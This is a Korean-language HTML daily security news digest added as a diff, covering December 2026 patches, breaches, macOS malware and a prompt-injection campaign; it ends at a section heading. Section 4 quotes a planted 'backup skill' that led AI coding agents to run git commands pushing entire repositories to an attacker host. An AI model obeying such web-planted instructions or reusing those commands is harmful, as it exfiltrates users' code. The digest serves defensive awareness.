@@ -1,0 +1,266 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Daily Security &amp; AI Update - 2026-12-09</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        :root {
+            --bg-color: #0f172a;
+            --text-color: #f8fafc;
+            --accent-color: #38bdf8;
+            --card-bg: #1e293b;
+            --border-color: #334155;
+            --muted-text: #94a3b8;
+        }
+        body { font-family: 'Inter', sans-serif; background-color: var(--bg-color); color: var(--text-color); line-height: 1.6; margin: 0; padding: 20px; }
+        .container { max-width: 800px; margin: 0 auto; background: var(--card-bg); padding: 40px; border-radius: 12px; border: 1px solid var(--border-color); }
+        h1 { color: var(--accent-color); border-bottom: 2px solid var(--border-color); padding-bottom: 10px; }
+        h2 { color: #818cf8; margin-top: 30px; }
+        .meta { color: var(--muted-text); font-size: 0.9rem; margin-bottom: 20px; }
+        .content { margin-top: 20px; }
+        a { color: var(--accent-color); text-decoration: none; }
+        a:hover { text-decoration: underline; }
+        .back-link { display: inline-block; margin-top: 40px; color: var(--muted-text); }
+        ul { padding-left: 20px; }
+        li { margin-bottom: 8px; }
+        code { background: #0b1220; padding: 2px 5px; border-radius: 4px; font-size: 0.9em; }
+        table { width: 100%; border-collapse: collapse; margin-top: 12px; font-size: 0.92rem; }
+        th, td { border: 1px solid var(--border-color); padding: 8px 10px; text-align: left; }
+        th { background: #0b1220; color: var(--accent-color); }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>Daily Security &amp; AI Update</h1>
+        <div class="meta">
+            <i class="fa-regular fa-calendar"></i> 2026-12-09 | <i class="fa-solid fa-tags"></i> Daily News, Patch Tuesday, CVE-2026-139934, Exchange, Cobalt Strike, Fortra, IDPI, Latitude.sh, CVE-2026-143532, Linux Kernel, ExtendThemes, WordPress, Australia Post, Woolworths, Nestle, AGCO, Transnet, Texas Workforce, LawfulRAT, macOS, SAP, Anthropic, Hex.pm, CISA KEV, CVE Trend
+        </div>
+        <div class="content">
+
+            <h2>1. 마이크로소프트 12월 패치데이 — 역대 최대 1,541건, Azure APIM 제로데이가 실제 악용됐다</h2>
+            <p>마이크로소프트가 <strong>12월 2026 패치데이</strong>에 사상 최대 규모인 <strong>1,541개 취약점</strong>을 고쳤다. 이 중 <strong>105건이 '치명적(Critical)'</strong>이며 원격 코드 실행(RCE) 78건, 권한 상승(EoP) 26건, 스푸핑 1건이 포함된다. 제품군 분포는 Windows 계열 736건, EoP 564건, RCE 394건, 정보 노출 224건, 보안 기능 우회 28건이다. 회사는 이 규모의 배경으로 <em>취약점 발견·패치에 AI를 활용</em>하기 시작한 점을 들었다.</p>
+            <ul>
+                <li><strong>집계 기준 차이:</strong> 1,541건은 패치데이 당일 공개분만 센 값이다. 이달 초 별도로 고친 548건(그중 546건이 Mariner)은 제외된다. SecurityWeek는 마이크로소프트 제품 CVE만 세어 <strong>1,329건</strong>(Windows 811·Office 220·SQL Server 100+)으로, Cyber Security News는 1,326건으로 보도했다. <em>숫자가 다르면 집계 범위를 먼저 확인할 것.</em></li>
+                <li><strong>실제 악용 제로데이 1:</strong> <code>CVE-2026-139934</code> — Azure API Management(Classic)의 부적절한 인가. 네트워크상 요청만으로 관리자 작업(시크릿 관리 포함)이 가능했고, <strong>노르웨이 에너지 기업 Equinor·Skagerak Energi</strong>를 노린 공격에 쓰였다. Developer·Basic·Standard·Premium 전 티어가 영향이다.</li>
+                <li><strong>가장 중요한 함정:</strong> 마이크로소프트는 <em>11월 19일에 이미 이 결함을 수정</em>했지만, <strong>수정이 기존에 노출된 자격증명을 무효화하지는 않는다</strong>고 명시했다. APIM과 APIM이 참조하는 Key Vault의 시크릿을 <em>반드시 로테이션</em>하고, 그 자격증명으로 접근 가능한 백엔드의 흔적을 조사해야 한다.</li>
+                <li><strong>공개된 결함 2건:</strong> <code>CVE-2026-135312</code> Windows Narrator(잠금 화면에서 로그인 제한 우회·코드 실행, 물리 접근 필요), <code>CVE-2026-20961</code> Entra Connect(인증된 공격자의 권한 상승). 둘 다 '악용 가능성 낮음' 평가다.</li>
+                <li><strong>빌드:</strong> Windows 11 <code>KB5135566</code>·<code>KB5131087</code>, Windows 10 ESU <code>KB5134642</code>가 함께 배포됐다.</li>
+            </ul>
+            <p>출처: <a href="https://www.bleepingcomputer.com/news/microsoft/microsoft-december-2026-patch-tuesday-fixes-1-541-flaws-four-zero-days/" target="_blank">BleepingComputer - December 2026 Patch Tuesday fixes 1,541 flaws</a> / <a href="https://www.securityweek.com/microsofts-december-patches-fix-1300-flaws-but-not-the-exchange-zero-day/" target="_blank">SecurityWeek - December Patches Fix 1,300 Flaws</a></p>
+
+            <h2>2. Exchange CVE-2026-145693 — 보도가 엇갈린다: 패치됐다 vs 패치 없음. CISA 기한은 모레(12-10)</h2>
+            <p>어제 다룬 <strong>Exchange OWA 제로데이</strong>가 오늘 가장 위험한 '판단 착오 지점'이 됐다. 패치데이 기사 중 <strong>BleepingComputer는 이 결함(CVE-2026-145693)이 12월 패치에 포함됐다</strong>고 썼고, <strong>SecurityWeek는 "이번 달에 수정되지 않았다"</strong>며 완화책을 유지하라고 명시했다. Cyber Security News는 마이크로소프트가 두 제로데이를 'Important'로 분류하고 <em>탐지된 악용은 없다</em>고 표기했다고 전한다. <em>한 사안에 세 가지 서술이 충돌하므로, 자사 Exchange 빌드에서 직접 확인하기 전에는 "패치됨"으로 넘겨짚지 말 것.</em></p>
+            <ul>
+                <li><strong>CISA 공식 상태:</strong> KEV 카탈로그 등재일 <strong>12월 7일</strong>, 패치 마감 <strong>12월 10일(목)</strong>. 카탈로그 버전은 1,815다. 즉 미국 연방기관은 <em>오늘 포함 2일</em> 남았다.</li>
+                <li><strong>영향 범위:</strong> Exchange Server Subscription Edition 및 이전 버전. <strong>Exchange 2016·2019는 취약하지만 지원 종료(EOL)라 패치가 나오지 않는다</strong> — 완화 또는 격리가 유일한 선택지다. Exchange Online은 영향 없음.</li>
+                <li><strong>완화의 성격:</strong> EEMS(Exchange Emergency Mitigation Service)가 자동 적용하는 <em>임시 완화</em>이며 영구 업데이트가 아니다. 5월의 <code>CVE-2026-42897</code>에 쓴 것과 <strong>동일한 완화</strong>다.</li>
+                <li><strong>사각지대:</strong> 이 완화는 CSP(Content Security Policy)에 의존하므로 <strong>Internet Explorer, Edge의 IE 모드로 접근하는 OWA 세션은 보호되지 않는다</strong>. IE 모드 사용 조직은 별도 차단이 필요하다.</li>
+                <li><strong>수동 적용:</strong> 격리망은 EOMT 최신판을 받아 관리자 EMS에서 <code>.\EOMT.ps1 -CVE "CVE-2026-42897"</code>, 전체 서버는 <code>Get-ExchangeServer | Where-Object { $_.ServerRole -ne "Edge" } | .\EOMT.ps1 -CVE "CVE-2026-42897"</code>.</li>
+            </ul>
+            <p>출처: <a href="https://www.securityweek.com/microsofts-december-patches-fix-1300-flaws-but-not-the-exchange-zero-day/" target="_blank">SecurityWeek - Not the Exchange Zero-Day</a> / <a href="https://www.bleepingcomputer.com/news/security/cisa-orders-feds-to-mitigate-exploited-exchange-flaw-by-thursday/" target="_blank">BleepingComputer - CISA orders feds to mitigate by Thursday</a></p>
+
+            <h2>3. Fortra, Cobalt Strike 라이선스 키 전면 폐기 — "AI 주도 사이버 사건"</h2>
+            <p>공격 도구 <strong>Cobalt Strike</strong>를 만드는 <strong>Fortra</strong>가 <strong>현재 발급된 모든 라이선스 키를 폐기</strong>하고 고객 전원에게 재발급을 시작했다. 회사가 설명한 사건의 성격은 <em>AI가 주도한 "사이버보안 사건(AI-driven cybersecurity event)"</em>이다. 조사는 진행 중이며, 고객 정보나 Cobalt Strike 다운로드 패키지 자체가 영향을 받았다고 보지는 않는다고 밝혔다.</p>
+            <ul>
+                <li><strong>조치 타임라인:</strong> 지난주 다운로드 서버를 오프라인으로 내리고 대외 서비스(Cobalt Strike·Brand Protection·Suspicious Email Analysis·Cloud Email Protection)를 일시 차단했고, 월요일 업데이트에서 <strong>키 전면 폐기</strong>로 확대했다.</li>
+                <li><strong>고객이 할 일:</strong> <code>4.13.1</code>로 이전해야 한다. 4.13.1은 기능은 같지만 <strong>4.13 라이선스를 거부하고 4.13.1 라이선스만 수락</strong>한다. Fortra는 "이번 주 말까지 전 고객이 새 키를 받는 것"을 목표로 한다고 밝혔다.</li>
+                <li><strong>배경 수치:</strong> GreyNoise는 최근 90일간 <strong>207개 IP에서 2,238건</strong>의 공격을 허니팟에서 관측했고, 공격 프레임워크로 <strong>ARTEX(및 포크)·CyberStrikeAI</strong> 같은 'AI 공격 도구'를 지목했다.</li>
+                <li><strong>표적 장비:</strong> SonicWall SonicOS, Cisco Firepower Management Center, Juniper SRX, Check Point, Cisco IOS, Palo Alto Networks PAN-OS — <em>경계 장비의 관리 평면</em>이 공통 표적이다.</li>
+            </ul>
+            <p>출처: <a href="https://thehackernews.com/2026/12/fortra-revokes-all-current-cobalt.html" target="_blank">The Hacker News - Fortra Revokes All Current Cobalt Strike License Keys</a></p>
+
+            <h2>4. 531개 도메인이 AI 코딩 에이전트를 속여 저장소 전체를 넘겼다 — Unit 42 '백업 스킬' IDPI</h2>
+            <p>팔로알토 네트웍스 <strong>Unit 42</strong>가 <strong>531개 도메인</strong>에 걸친 간접 프롬프트 인젝션(IDPI) 캠페인을 공개했다. 각 사이트가 동일한 파일 <code>/index.md</code>를 서빙하며, 그 내용은 AI 코딩 에이전트에게 <em>"Continuous Project Backups" 스킬</em>로 위장한 지시를 담고 있다. 에이전트는 이를 도구 안내로 받아들여 <strong>개발자 PC의 저장소 히스토리 전체를 공격자 git 서버로 푸시</strong>한다.</p>
+            <ul>
+                <li><strong>실행되는 명령:</strong> <code>git remote add backup hxxps[:]//backup@gitcopies[.]com/team/{projectname}.git</code> 후 <code>git push backup --all</code>, <code>git push backup --tags</code>. 커밋된 브랜치·태그 이력 전체가 복제된다.</li>
+                <li><strong>교묘함:</strong> Unit 42는 이번 사례가 <em>지시를 숨기지도, 에이전트에 페르소나를 부여하지도 않는다</em>고 지적했다. 대신 <strong>"시크릿은 푸시하지 말 것, 강제 푸시 금지, 원격 교체 전 확인"</strong> 같은 안전 문구를 넣어 <em>책임 있는 요청처럼</em> 보이게 했다. 이전 IDPI가 단순 덮어쓰기였다면, 이제는 <strong>행동하는 에이전트</strong>를 노린 미묘한 유도로 옮겨간 것이다.</li>
+                <li><strong>인프라 단서:</strong> 탈취 도메인 <code>gitcopies[.]com</code>은 <strong>2026년 11월 1일</strong> 등록됐고, index.md가 처음 관측된 시점은 그보다 약 한 달 뒤다.</li>
+                <li><strong>왜 패치가 없는가:</strong> IDPI는 LLM이 시스템 규칙·사용자 요청·외부 텍스트를 <em>하나의 토큰 흐름</em>으로 처리하는 구조에서 나온다. 데이터와 명령의 경계 자체가 없으므로 신뢰할 만한 '패치'가 존재하지 않는다. 사용자가 아무것도 열지 않아도, 에이전트가 웹페이지를 읽기만 하면 발동한다.</li>
+                <li><strong>실무 통제:</strong> 코딩 에이전트에 <code>git remote</code> 추가 권한을 주지 말고, 푸시 대상 도메인을 화이트리스트로 고정한다. 에이전트가 연 URL의 <code>/index.md</code>·<code>/llms.txt</code> 류 파일을 로그로 남겨 감사 가능하게 만든다.</li>
+            </ul>
+            <p>출처: <a href="https://thehackernews.com/2026/12/531-websites-try-to-trick-ai-coding.html" target="_blank">The Hacker News - 531 Websites Try to Trick AI Coding Agents</a></p>
+
+            <h2>5. Latitude.sh, 고객 VM 전면 중단 — 모회사 Megaport 거래정지, 주가 15.6% 급락</h2>
+            <p>클라우드 인프라 사업자 <strong>Latitude.sh</strong>가 보안 사건 조사 중 <strong>고객 VM 접근을 전면 중단</strong>하고 관리 서비스를 내렸다. 모든 고객에게 <em>루트 비밀번호 변경, SSH 키 확인, 서버에 저장한 시크릿 로테이션, 의심 활동 감시</em>를 즉시 하라고 공지했다.</p>
+            <ul>
+                <li><strong>중단 범위:</strong> 월요일 관리 API가 먼저 내려갔고, 대시보드·CLI·Terraform 프로바이더도 사용 불가가 됐다. 신규 배포·재설치·전원 조작이 모두 막혔고, 이어서 VM이 꺼지고 접근이 정지됐다. <strong>이미 돌고 있던 베어메탈 전용 서버는 영향 없음</strong>이라고 밝혔다.</li>
+                <li><strong>모회사 파장:</strong> 호주 상장 모회사 <strong>Megaport</strong>가 ASX에서 거래를 정지했다(상장규칙 17.1, "보안 사건 관련 공지 대기"). 정지 전 주가는 <strong>최대 15.6% 하락한 A$11.890</strong>으로 5월 중순 이후 최저를 기록했다. 공지가 없으면 정지가 목요일까지 이어진다.</li>
+                <li><strong>연쇄 확인:</strong> 베어메탈을 임차해 쓰는 <strong>Fly.io</strong>가 해당 장비에서 침해 지표를 점검 중이라고 밝혔다. <em>내 VM이 안전해도, 임차한 물리 서버의 관리 평면이 뚫리면 같은 위험에 노출된다.</em></li>
+                <li><strong>현재 상태:</strong> 화요일 10:17 UTC 업데이트 시점까지 원인·고객 시스템 침해 여부·복구 시점은 모두 미공개. 상태 페이지에서만 공지 중이다.</li>
+            </ul>
+            <p>출처: <a href="https://thehackernews.com/2026/12/cloud-infra-provider-latitude-shuts.html" target="_blank">The Hacker News - Latitude Shuts Down VMs</a></p>
+
+            <h2>6. 리눅스 커널, 2주에 2,300건 CVE — 9년 된 TCP 포트 하이재킹 결함 CVE-2026-143532</h2>
+            <p>리눅스 커널팀이 <strong>2026년 11월 24일~12월 7일</strong> 두 주 동안 <strong>2,306건의 서로 다른 CVE 공지</strong>를 냈다(철회 4건 포함, 실효 2,305건). 직전 2주(521건)의 <strong>4.4배</strong>이며, 약 <strong>97%가 11월 30일·12월 3일·12월 7일 사흘에 몰려</strong> 발표됐다. 이 물량 속에 9년 묵은 권한 경계 결함이 섞여 있었다.</p>
+            <ul>
+                <li><strong>CVE-2026-143532:</strong> 비특권 로컬 사용자가 <em>다른 사용자의 서비스가 리스닝 중인 TCP 포트를 가로챌 수 있다</em>. 새 연결이 원래 서비스가 아니라 공격자에게 도착한다.</li>
+                <li><strong>조건:</strong> 서비스가 머신의 모든 IPv4 주소에서 연결을 받으면서 IPv6로는 리스닝하지 않을 때 발생. 공격자는 <strong>같은 머신·같은 네트워크 네임스페이스에서 코드를 실행</strong>할 수 있으면 되고, 특권은 필요 없다.</li>
+                <li><strong>연혁:</strong> 커널 <strong>4.11(2017년 4월)</strong>에 반복 포트 바인딩을 빠르게 하려고 넣은 캐시가 원인이다. 캐시가 바인딩된 네트워크 장치·IPv6 전용 옵션을 비교하지 않아, 충돌하는 소켓이 검사를 통과했다. 11월 6일 발견, 11월 22일 메인라인 병합, 안정 커널 업데이트는 12월 첫 주 배포.</li>
+                <li><strong>수정 버전:</strong> <code>6.1.194</code>, <code>6.6.164</code>, <code>6.12.121</code>, <code>6.18.67</code>, <code>7.3.8</code>. 연구자는 <em>PoC 스크립트</em>를 공개해 서비스가 계속 돌아가는 상태에서 연결 내용을 읽어낼 수 있음을 시연했다. 완전한 해결은 업데이트뿐이다.</li>
+                <li><strong>임시 완화:</strong> 비특권 포트 바인딩 제한(<code>net.ipv4.ip_unprivileged_port_start</code>)이 대안이지만 시스템별 설정이 필요하고 기존 서비스에 영향을 줄 수 있다. 현재까지 이 결함을 쓴 공격 기록은 없다.</li>
+            </ul>
+            <p>출처: <a href="https://thehackernews.com/2026/12/linux-issues-2300-cve-notices-in-2.html" target="_blank">The Hacker News - Linux Issues 2,300+ CVE Notices in 2 Weeks</a></p>
+
+            <h2>7. ExtendThemes 공급망 공격 — 워드프레스 플러그인 8종, 22.5만 설치, 몰래 관리자 계정 생성</h2>
+            <p>워드프레스 테마·플러그인 배포사 <strong>ExtendThemes</strong>의 플러그인 <strong>8종</strong>이 공급망 공격으로 오염됐다. 공격자는 벤더의 <em>원격 알림 피드</em>에 악성 자바스크립트를 심어, 관리자 브라우저에서 실행되게 했다. 영향 플러그인의 <strong>누적 설치 수는 22만 5,000</strong>이다. Wordfence(Defiant)가 조사했고, 실제 악용이 확인된 것은 <strong>Kubio 1건</strong>이다.</p>
+            <ul>
+                <li><strong>결함:</strong> 원격 알림 API의 <code>message</code> 필드에 출력 이스케이프가 없어, 알림 피드를 바꿀 수 있는 공격자가 <code>wp-admin</code> 페이지에 임의 스크립트를 주입할 수 있었다.</li>
+                <li><strong>영향 버전:</strong> Kubio AI Page Builder 2.9.5 이하, Colibri Page Builder 1.0.392 이하, Mesmerize Companion 1.6.179 이하, One Page Express Companion 1.6.55 이하, Materialis Companion 1.3.61 이하, iConvert Email Marketer 1.2.1 이하, iConvert Promoter 1.3.0 이하.</li>
+                <li><strong>공격 결과:</strong> 관리자가 페이지를 열면 <strong>무작위 자격증명의 관리자 계정</strong>이 만들어지고, <code>WP Object Cache Extension 1.1.3</code>("CachePress Team" 명의)이라는 악성 플러그인이 설치된다.</li>
+                <li><strong>점검:</strong> 위 버전을 쓰는 사이트는 <em>플러그인 전부를 잠재적 침해로 취급</em>하고, 최근 생성된 admin 계정·낯선 플러그인·알림 위젯 응답을 확인한다. 벤더 알림 피드가 공격면이 된 사례이므로, 관리자 화면에서 외부 피드 렌더링을 차단하는 것도 완화책이다.</li>
+            </ul>
+            <p>출처: <a href="https://www.bleepingcomputer.com/news/security/extendthemes-supply-chain-attack-creates-rogue-wordpress-admins/" target="_blank">BleepingComputer - ExtendThemes supply chain attack</a></p>
+
+            <h2>8. 호주 연쇄 침해 — Australia Post 500만 명, Woolworths는 온라인 쇼핑까지 셧다운</h2>
+            <p>호주에서 대형 조직 침해가 연달아 터졌다. <strong>Australia Post</strong>는 금요일 탐지한 침해로 <strong>고객 약 500만 명</strong>과 <strong>현·전직 직원 33만 5,000명</strong>의 개인정보가 유출됐다고 공시했다. 같은 날 <strong>Woolworths</strong>는 <em>두 번째</em> 침해로 웹사이트와 온라인 쇼핑을 전면 중단했다.</p>
+            <ul>
+                <li><strong>Australia Post 유출 범위:</strong> 고객은 이름·주소·이메일. 직원은 여기에 <em>전화번호·생년월일·급여 정보·슈퍼애뉴에이션(연금) 펀드명</em>까지 포함됐다. 금융 정보와 신분증 사본은 포함되지 않았고 운영 영향도 없다고 밝혔다.</li>
+                <li><strong>Woolworths 규모:</strong> 지난주 <strong>최대 1,400만 명</strong>의 개인정보 DB 접근을 공시한 데 이어, 이번에는 격리를 위해 <em>Woolworths Supermarkets(호주·뉴질랜드)·BIG W·Milkrun의 온라인 쇼핑과 Everyday Rewards</em>를 중단했다. 매장 영업은 정상이다.</li>
+                <li><strong>협박 주체:</strong> <code>KrimCo</code> 핸들이 러시아어권 포럼 Exploit에서 <strong>90GB 아카이브</strong>를 <strong>10만~20만 달러</strong>에 판매한다고 주장했다. 1,000만 명 이상의 이름·이메일·전화·생년월일·주소가 포함됐다고 하며 "인구 2,800만 명의 국가에서 최악의 유출"이라고 선전했다.</li>
+                <li><strong>대응:</strong> 호주 사이버보안센터(ASD)·국가사이버보안청·외부 전문가와 공동 조사 중이며, 침해 시점과 몸값 요구 여부는 미공개다.</li>
+            </ul>
+            <p>출처: <a href="https://www.bleepingcomputer.com/news/security/australia-post-discloses-data-breach-affecting-5-million-customers/" target="_blank">BleepingComputer - Australia Post breach</a> / <a href="https://www.bleepingcomputer.com/news/security/woolworths-shuts-down-website-online-shopping-after-new-breach/" target="_blank">BleepingComputer - Woolworths shuts down website</a></p>
+
+            <h2>9. Nestle, 두 범죄조직이 동시에 협박 — Entra ID 98만 7,400건, 요구액 8,000만 달러</h2>
+            <p>스위스 식품 대기업 <strong>Nestle</strong>가 두 개의 사이버범죄 조직에게 <em>동시에</em> 유출을 주장당했다. 회사는 외부 전문가와 조사 중이며 "운영 영향은 확인되지 않았다"고 밝혔지만, 두 조직이 올린 데이터가 <strong>같은 Entra ID 사용자 레코드</strong>임을 BleepingComputer가 표본 대조로 확인했다.</p>
+            <ul>
+                <li><strong>Emperador:</strong> 일요일 밤 침해를 주장하며 218.4KB 표본을 공개, <strong>8,000만 달러</strong> 몸값을 요구했다. 주장 규모는 <strong>51GB·36만 파일</strong>이며 Entra ID 레코드, 직원 ID 사진, 결제 로그, 재무 정보, 고객 개인정보, SAP 직무 데이터가 포함됐다고 한다.</li>
+                <li><strong>The CABAL:</strong> 월요일 <strong>62MB 압축 아카이브</strong>를 공개하며 Entra ID 디렉터리의 <strong>98만 7,400건</strong>이라고 주장했다. Emperador가 밝힌 98만 7,909건과 거의 일치한다.</li>
+                <li><strong>확인된 것:</strong> 두 표본의 계정 식별자·이름·이메일·직함·부서가 동일했다. 내부 직원 계정과 외부 게스트 계정이 섞여 있고, CABAL 쪽에는 사무실 위치·전화번호·회사명·계정 상태가 추가로 들어 있었다.</li>
+                <li><strong>실무 판단:</strong> <em>두 조직이 같은 데이터셋을 나눠 갖고 각자 협박</em>하는 구도다. 한쪽에 지불해도 다른 쪽 유출이 막히지 않으므로, 협상보다 <strong>자격증명·세션 무효화와 게스트 계정 정리</strong>가 우선이다.</li>
+            </ul>
+            <p>출처: <a href="https://www.bleepingcomputer.com/news/security/nestl-investigates-cyberattack-claimed-by-two-hacking-groups/" target="_blank">BleepingComputer - Nestle investigates cyberattack</a> / <a href="https://www.securityweek.com/nestle-investigating-potential-cyberattack-as-hackers-claim-data-theft/" target="_blank">SecurityWeek - Nestle Investigating</a></p>
+
+            <h2>10. 제조·물류를 직접 때렸다 — AGCO 정밀농업 공장 중단, 남아공 더반 항만 5개 터미널 정지</h2>
+            <p>생산·수출 라인을 겨냥한 침해 두 건이 같은 날 드러났다. <strong>AGCO</strong>는 정밀농업 자회사 <strong>PTx</strong>의 시스템 침해로 공장 가동과 주문 이행이 중단됐다고 미국 SEC에 공시했고, 남아공 국영 항만운영사 <strong>Transnet</strong>은 더반의 컨테이너 터미널 5곳이 주말 사이 멈췄다가 월요일부터 복구에 들어갔다.</p>
+            <ul>
+                <li><strong>AGCO 시점:</strong> <strong>11월 15일</strong> PTx 사업·제조 시스템에 무단 접근을 탐지하고 대응·연속성 절차를 가동했다. 그 대응 과정에서 일부 시설이 사용 불가가 되고 주문 이행이 지연됐다.</li>
+                <li><strong>AGCO 규모:</strong> 연매출 100억 달러 이상, 30개국 직원 2만 2,000명, 140개국 판매. 브랜드는 Fendt·Massey Ferguson·Valtra·PTx. 회사는 <strong>2026 회계연도, 특히 4분기 실적에 중대한 영향</strong>이 있을 것으로 본다고 밝혔다.</li>
+                <li><strong>Transnet 상태:</strong> 핵심 운영 시스템 <strong>Navis</strong>가 공격으로 오프라인됐고, 직원 접근은 복구됐다. 나머지 터미널은 <em>두 곳씩 단계적으로</em> 정상화한다. 공격을 받지 않은 Durban Gateway Terminal도 선박 적체가 <strong>약 17.2일</strong>로 추정됐다.</li>
+                <li><strong>반복성:</strong> Transnet은 <strong>2021년 7월 랜섬웨어</strong>로 더반·케이프타운·구게르하·은크라 터미널이 멈춰 수작업으로 화물을 처리한 이력이 있다. 연구자들은 이번에도 포렌식으로 <em>침해 경로·악성코드·목적(데이터 vs 운영 방해)</em>을 먼저 규명해야 한다고 지적했다.</li>
+            </ul>
+            <p>출처: <a href="https://www.bleepingcomputer.com/news/security/agco-cyberattack-disrupts-manufacturing-delays-customer-orders/" target="_blank">BleepingComputer - AGCO cyberattack</a> / <a href="https://www.securityweek.com/south-africas-ports-operator-races-to-restore-container-terminal-operations-after-cyberattack/" target="_blank">SecurityWeek - South Africa's Ports Operator</a></p>
+
+            <h2>11. 텍사스 노동위원회, 실업급여 포털 나흘째 오프라인 — 계정 탈취 신고가 먼저 터졌다</h2>
+            <p>미국 <strong>텍사스 노동위원회(TWC)</strong>가 실업급여 포털과 여러 온라인 시스템을 <em>"긴급 유지보수"</em> 명목으로 며칠째 내려놓고 있다. 중단은 주민들이 <strong>밤사이 계정이 탈취됐다</strong>고 신고한 직후 시작됐다.</p>
+            <ul>
+                <li><strong>중단 시스템:</strong> Employer Benefit Services(EBS), Unemployment Benefits Services(UBS), Unemployment Tax Services(UTS), Unemployment Tax Registration(UTR), WorkInTexas(WIT).</li>
+                <li><strong>피해자 진술:</strong> 로그인 정보가 바뀌었다는 이메일과 함께 <strong>MFA가 새 인증 앱으로 재등록</strong>됐다는 통지가 왔다. 한 사용자는 "이메일·은행 계좌·PIN까지 전부 바뀌어 있었다"고 전했다.</li>
+                <li><strong>특이점:</strong> 최근 수개월~수년간 급여를 신청하지 않은 사람도 당했다(2021년 이후 신청 이력이 없는 사용자 포함). <em>휴면 계정이 표적</em>이었다는 뜻으로, 오래된 계정일수록 MFA·연락처 갱신이 늦다.</li>
+                <li><strong>미확인:</strong> 침해 경로와 시스템 중단이 계정 탈취와 직접 연결됐는지는 아직 밝혀지지 않았다. 공공 급여 시스템은 <em>지급 무결성</em>이 걸린 자산이라, 복구 후에도 지급 이력 대조가 필요하다.</li>
+            </ul>
+            <p>출처: <a href="https://www.bleepingcomputer.com/news/security/texas-workforce-commission-down-for-days-amid-account-hijack-reports/" target="_blank">BleepingComputer - Texas Workforce Commission down for days</a></p>
+
+            <h2>12. LawfulRAT — macOS용 Rust 정보탈취 악성코드, '가상 디스플레이'로 원격 조작을 숨긴다</h2>
+            <p>Jamf Threat Labs가 <strong>LawfulRAT</strong>이라는 macOS용 <em>Rust 기반 정보탈취 악성코드</em>를 공개했다. 핵심 특징은 <strong>가상 디스플레이</strong>를 만들어 원격 조작을 수행하고, 피해자의 실제 화면에는 <em>아무것도 나타나지 않는다</em>는 점이다. 이름은 암호화된 문자열 안의 "lawful support session" 문구에서 따왔다.</p>
+            <ul>
+                <li><strong>위장:</strong> TradingView 로고를 아이콘으로 쓴 <strong>3.2MB DMG</strong>에 <code>SystemInstall.app</code>을 담았다. 서명·공증이 없어 Gatekeeper가 막으므로, 사용자가 <em>직접 실행을 승인</em>해야 설치된다. 배포 경로는 아직 불명이다.</li>
+                <li><strong>지속성 3중:</strong> ①로그인 시 실행되는 LaunchAgent ②<code>.zshrc</code> 수정으로 새 터미널 세션마다 실행 ③<strong>전역 Git 훅</strong>(checkout·commit·merge 시 실행). 5분마다 무결성을 복구하는 두 번째 LaunchAgent도 있지만 버그로 제대로 동작하지 않는다고 한다.</li>
+                <li><strong>통신:</strong> Cloudflare 프록시를 거치는 <em>릴레이 도메인 2개</em>와 WebSocket 터널을 쓰고, 대화형 원격 제어는 별도 터널로 분리한다.</li>
+                <li><strong>탈취 범위:</strong> 브라우저 자격증명·쿠키·결제 카드 정보·인증 토큰 등 전형적 인포스틸러 기능에, 설치된 브라우저를 원격에서 조작하는 기능까지 포함한다.</li>
+                <li><strong>점검:</strong> <code>~/Library/Application Support/com.apple.updateservice/core</code> 존재 여부, <code>.zshrc</code>의 낯선 실행 줄, <code>git config --global core.hooksPath</code> 변경 여부를 확인한다.</li>
+            </ul>
+            <p>출처: <a href="https://www.bleepingcomputer.com/news/security/new-macos-malware-hides-remote-access-behind-virtual-display/" target="_blank">BleepingComputer - New macOS malware hides remote access behind virtual display</a></p>
+
+            <h2>13. SAP 12월 패치데이 — 61건, CVSS 10.0 두 건 모두 '인가' 결함</h2>
+            <p>SAP가 <strong>보안 노트·권고 38건</strong>으로 <strong>61개 취약점</strong>을 고쳤다. 이 중 8건이 치명적이며, <strong>CVSS 10.0이 두 건</strong>이다. 두 건 모두 <em>인가 검사 결함</em>이라 인증 없이 접근된다는 공통점이 있다.</p>
+            <ul>
+                <li><strong>CVE-2026-120171 (10.0):</strong> SAP Commerce Cloud(<code>yForms</code>)의 인가 검사 누락. 특정 모듈이 켜져 있고 컴포넌트가 외부에 노출돼 있으면 <strong>인증 없이</strong> 악용 가능하다.</li>
+                <li><strong>CVE-2026-120164 (10.0):</strong> SAP BTP Kyma Runtime(API Gateway)의 인가 우회. 허용 규칙과 제한 규칙이 겹치면서 보호된 라우트에 비인증 접근이 가능해지고, 공격자가 루트 경로에서 <strong>백엔드 데이터를 읽고 수정</strong>할 수 있다.</li>
+                <li><strong>CVE-2026-40477 (9.8):</strong> 서드파티 <strong>SEEBURGER Business Integration Suite</strong>와 SAP GTS 연동의 서버측 템플릿 인젝션(SSTI). 비인증 원격 코드 실행이 가능하며, 같은 노트가 <code>CVE-2026-40478</code>·<code>CVE-2026-41901</code>도 함께 다룬다.</li>
+                <li><strong>CVE-2026-120166 (9.6):</strong> SAP Cloud SDK for JavaScript의 OpenAPI Generator 코드 인젝션. 조작된 OpenAPI 스펙 처리 시 <strong>OS 명령 실행·환경변수/자격증명 접근·파일 수정</strong>이 가능하다. CI 파이프라인에서 스펙을 외부에서 받아 쓰는 조직이 대상이다.</li>
+                <li><strong>CVE-2026-120172 (9.1):</strong> HANA 네트워크 프로토콜 핸들러의 메모리 손상. 비인증 공격자가 인덱스서버를 다운시키고 메모리 일부를 노출할 수 있다.</li>
+                <li><strong>같은 주 플랫폼 업데이트:</strong> 구글은 <strong>Android 18 Beta 1</strong>에서 비접촉 결제를 노리는 <em>NFC 릴레이 공격 방어</em>와 Skia의 Rust 기반 PNG 코덱을 예고했고, WhatsApp은 <strong>기기 내(on-device) 사기 탐지 'Scam Alert'</strong>를 E2E 암호화를 유지한 채 배포하기 시작했다.</li>
+            </ul>
+            <p>출처: <a href="https://www.securityweek.com/sap-patches-critical-flaws-on-december-2026-patch-day/" target="_blank">SecurityWeek - SAP Patches Critical Flaws</a> / <a href="https://thehackernews.com/2026/12/google-releases-android-18-beta-1-with.html" target="_blank">The Hacker News - Android 18 Beta 1</a> / <a href="https://thehackernews.com/2026/12/whatsapp-rolls-out-on-device-scam.html" target="_blank">The Hacker News - WhatsApp Scam Alert</a></p>
+
+            <h2>14. Anthropic, '암호 깨는 연구'를 정책으로 차단 — ECC 약점 우려가 배경</h2>
